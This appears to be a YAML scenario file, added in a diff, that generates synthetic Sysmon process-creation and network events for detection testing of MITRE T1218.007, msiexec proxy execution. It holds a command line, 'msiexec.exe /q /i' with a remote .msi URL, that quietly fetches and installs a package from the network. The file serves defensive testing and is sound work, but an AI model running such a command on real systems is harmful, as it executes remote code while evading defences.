@@ -1,0 +1,271 @@
+type: scenario
+description: |
+  The Windows Installer is asked to install a package from a URL. Sysmon EID 1
+  (Process Create) records a parent process, for example cmd.exe, starting
+  msiexec.exe with `/i` and a package URL, for example a .msi file on
+  github.com. A second EID 1 records services.exe starting the Windows
+  Installer service, msiexec.exe with `/V`, as SYSTEM. Sysmon EID 3 (Network
+  Connect) then records that service process, by process ID and process GUID,
+  opening an outbound TCP connection, for example to port 443 on a public
+  address. The events record the launches and the connection, not what the
+  package contained or what it ran.
+tags: [eid1, eid3]
+mitre:
+  tactics: [defense-evasion]
+  techniques: [T1218.007]
+
+state:
+  domain_short:               CORP
+  domain_tld:                 local
+  domain_short_lower:         fn.lower(ref.domain_short)
+  domain_fqdn:                "${ref.domain_short_lower}.${ref.domain_tld}"
+  computer:                   gen.hostname(class=windows-server, domain=ref.domain_fqdn)
+  sysmon_pid:                 gen.int(min=1000, max=2999)
+  sysmon_tid:                 gen.int(min=1000, max=9999)
+  network_sysmon_tid:         gen.int(min=1000, max=9999)
+  client_record_id:           gen.int(min=5000, max=399999)
+  service_record_id:          gen.int(min=400000, max=799999)
+  network_record_id:          gen.int(min=800000, max=1199999)
+  user_name:                  gen.username()
+  user:                       "${ref.domain_short}\\${ref.user_name}"
+  current_directory:          "C:\\Users\\${ref.user_name}\\"
+  logon_guid_raw:             fn.upper(gen.uuid())
+  logon_guid:                 "{${ref.logon_guid_raw}}"
+  logon_id_hex:               gen.hex(len=5, case=lower)
+  logon_id:                   "0x${ref.logon_id_hex}"
+  client_guid_raw:            fn.upper(gen.uuid())
+  client_process_guid:        "{${ref.client_guid_raw}}"
+  client_process_id:          gen.int(min=3000, max=5999)
+  client_parent_guid_raw:     fn.upper(gen.uuid())
+  client_parent_process_guid: "{${ref.client_parent_guid_raw}}"
+  client_parent_process_id:   gen.int(min=9000, max=9999)
+  client_parent_image:        "C:\\Windows\\System32\\cmd.exe"
+  client_parent_command_line: '"C:\Windows\system32\cmd.exe" '
+  package_url:                "https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1218.007/src/T1218.007_JScript.msi"
+  # cmd.exe passes the command on with a doubled space after the image.
+  client_command_line:        'msiexec.exe  /q /i "${ref.package_url}"'
+  system_logon_guid_raw:      fn.upper(gen.uuid())
+  system_logon_guid:          "{${ref.system_logon_guid_raw}}"
+  process_guid_raw:           fn.upper(gen.uuid())
+  process_guid:               "{${ref.process_guid_raw}}"
+  process_id:                 gen.int(min=6000, max=8999)
+  services_guid_raw:          fn.upper(gen.uuid())
+  services_process_guid:      "{${ref.services_guid_raw}}"
+  services_process_id:        gen.int(min=500, max=999)
+  source_ip_octet:            gen.int(min=10, max=250)
+  source_ip:                  "10.0.1.${ref.source_ip_octet}"
+  source_port:                gen.int(min=49152, max=65535)
+  dest_ip:                    "192.30.255.112"
+  dest_port:                  443
+
+steps:
+  - emit:
+      event_type: windows.wineventlog@v1
+      fields:
+        System:
+          Provider:
+            "@Name": Microsoft-Windows-Sysmon
+            "@Guid": "{5770385F-C22A-43E0-BF4C-06F5698FFBD9}"
+          EventID: 1
+          Version: 5
+          Level: 4
+          Task: 1
+          Opcode: 0
+          Keywords: "0x8000000000000000"
+          TimeCreated:
+            "@SystemTime": gen.timestamp(format=wineventlog)
+          EventRecordID: ref.client_record_id
+          Correlation: {}
+          Execution:
+            "@ProcessID": ref.sysmon_pid
+            "@ThreadID": ref.sysmon_tid
+          Channel: Microsoft-Windows-Sysmon/Operational
+          Computer: ref.computer
+          Security:
+            "@UserID": S-1-5-18
+        EventData:
+          Data:
+            - "@Name": RuleName
+              "#text": "-"
+            - "@Name": UtcTime
+              "#text": gen.timestamp(format=sysmon)
+            - "@Name": ProcessGuid
+              "#text": ref.client_process_guid
+            - "@Name": ProcessId
+              "#text": ref.client_process_id
+            - "@Name": Image
+              "#text": "C:\\Windows\\System32\\msiexec.exe"
+            - "@Name": FileVersion
+              "#text": "5.0.14393.2430 (rs1_release_inmarket_aim.180806-1810)"
+            - "@Name": Description
+              "#text": "Windows® installer"
+            - "@Name": Product
+              "#text": Windows Installer - Unicode
+            - "@Name": Company
+              "#text": Microsoft Corporation
+            - "@Name": OriginalFileName
+              "#text": msiexec.exe
+            - "@Name": CommandLine
+              "#text": ref.client_command_line
+            - "@Name": CurrentDirectory
+              "#text": ref.current_directory
+            - "@Name": User
+              "#text": ref.user
+            - "@Name": LogonGuid
+              "#text": ref.logon_guid
+            - "@Name": LogonId
+              "#text": ref.logon_id
+            - "@Name": TerminalSessionId
+              "#text": 2
+            - "@Name": IntegrityLevel
+              "#text": High
+            - "@Name": Hashes
+              "#text": "MD5=F10B3635225BE24A677CB3BB71824D07,SHA256=B5D755B0B561AA8FDAFF156E3715A333179B14C171EFB53392D4D806D14CF9C9"
+            - "@Name": ParentProcessGuid
+              "#text": ref.client_parent_process_guid
+            - "@Name": ParentProcessId
+              "#text": ref.client_parent_process_id
+            - "@Name": ParentImage
+              "#text": ref.client_parent_image
+            - "@Name": ParentCommandLine
+              "#text": ref.client_parent_command_line
+            - "@Name": ParentUser
+              "#text": ref.user
+
+  - emit:
+      event_type: windows.wineventlog@v1
+      fields:
+        System:
+          Provider:
+            "@Name": Microsoft-Windows-Sysmon
+            "@Guid": "{5770385F-C22A-43E0-BF4C-06F5698FFBD9}"
+          EventID: 1
+          Version: 5
+          Level: 4
+          Task: 1
+          Opcode: 0
+          Keywords: "0x8000000000000000"
+          TimeCreated:
+            "@SystemTime": gen.timestamp(format=wineventlog)
+          EventRecordID: ref.service_record_id
+          Correlation: {}
+          Execution:
+            "@ProcessID": ref.sysmon_pid
+            "@ThreadID": ref.sysmon_tid
+          Channel: Microsoft-Windows-Sysmon/Operational
+          Computer: ref.computer
+          Security:
+            "@UserID": S-1-5-18
+        EventData:
+          Data:
+            - "@Name": RuleName
+              "#text": "-"
+            - "@Name": UtcTime
+              "#text": gen.timestamp(format=sysmon)
+            - "@Name": ProcessGuid
+              "#text": ref.process_guid
+            - "@Name": ProcessId
+              "#text": ref.process_id
+            - "@Name": Image
+              "#text": "C:\\Windows\\System32\\msiexec.exe"
+            - "@Name": FileVersion
+              "#text": "5.0.14393.2430 (rs1_release_inmarket_aim.180806-1810)"
+            - "@Name": Description
+              "#text": "Windows® installer"
+            - "@Name": Product
+              "#text": Windows Installer - Unicode
+            - "@Name": Company
+              "#text": Microsoft Corporation
+            - "@Name": OriginalFileName
+              "#text": msiexec.exe
+            - "@Name": CommandLine
+              "#text": "C:\\Windows\\system32\\msiexec.exe /V"
+            - "@Name": CurrentDirectory
+              "#text": "C:\\Windows\\system32\\"
+            - "@Name": User
+              "#text": "NT AUTHORITY\\SYSTEM"
+            - "@Name": LogonGuid
+              "#text": ref.system_logon_guid
+            - "@Name": LogonId
+              "#text": "0x3e7"
+            - "@Name": TerminalSessionId
+              "#text": 0
+            - "@Name": IntegrityLevel
+              "#text": System
+            - "@Name": Hashes
+              "#text": "MD5=F10B3635225BE24A677CB3BB71824D07,SHA256=B5D755B0B561AA8FDAFF156E3715A333179B14C171EFB53392D4D806D14CF9C9"
+            - "@Name": ParentProcessGuid
+              "#text": ref.services_process_guid
+            - "@Name": ParentProcessId
+              "#text": ref.services_process_id
+            - "@Name": ParentImage
+              "#text": "C:\\Windows\\System32\\services.exe"
+            - "@Name": ParentCommandLine
+              "#text": "C:\\Windows\\system32\\services.exe"
+            - "@Name": ParentUser
+              "#text": "NT AUTHORITY\\SYSTEM"
+
+  # No wait step: detections that join the launch and the connection by
+  # process need both in the same search window.
+  - emit:
+      event_type: windows.wineventlog@v1
+      fields:
+        System:
+          Provider:
+            "@Name": Microsoft-Windows-Sysmon
+            "@Guid": "{5770385F-C22A-43E0-BF4C-06F5698FFBD9}"
+          EventID: 3
+          Version: 5
+          Level: 4
+          Task: 3
+          Opcode: 0
+          Keywords: "0x8000000000000000"
+          TimeCreated:
+            "@SystemTime": gen.timestamp(format=wineventlog)
+          EventRecordID: ref.network_record_id
+          Correlation: {}
+          Execution:
+            "@ProcessID": ref.sysmon_pid
+            "@ThreadID": ref.network_sysmon_tid
+          Channel: Microsoft-Windows-Sysmon/Operational
+          Computer: ref.computer
+          Security:
+            "@UserID": S-1-5-18
+        EventData:
+          Data:
+            - "@Name": RuleName
+              "#text": "-"
+            - "@Name": UtcTime
+              "#text": gen.timestamp(format=sysmon)
+            - "@Name": ProcessGuid
+              "#text": ref.process_guid
+            - "@Name": ProcessId
+              "#text": ref.process_id
+            - "@Name": Image
+              "#text": "C:\\Windows\\system32\\msiexec.exe"
+            - "@Name": User
+              "#text": "NT AUTHORITY\\SYSTEM"
+            - "@Name": Protocol
+              "#text": tcp
+            - "@Name": Initiated
+              "#text": "true"
+            - "@Name": SourceIsIpv6
+              "#text": "false"
+            - "@Name": SourceIp
+              "#text": ref.source_ip
+            - "@Name": SourceHostname
+              "#text": "-"
+            - "@Name": SourcePort
+              "#text": ref.source_port
+            - "@Name": SourcePortName
+              "#text": "-"
+            - "@Name": DestinationIsIpv6
+              "#text": "false"
+            - "@Name": DestinationIp
+              "#text": ref.dest_ip
+            - "@Name": DestinationHostname
+              "#text": "-"
+            - "@Name": DestinationPort
+              "#text": ref.dest_port
+            - "@Name": DestinationPortName
+              "#text": "-"
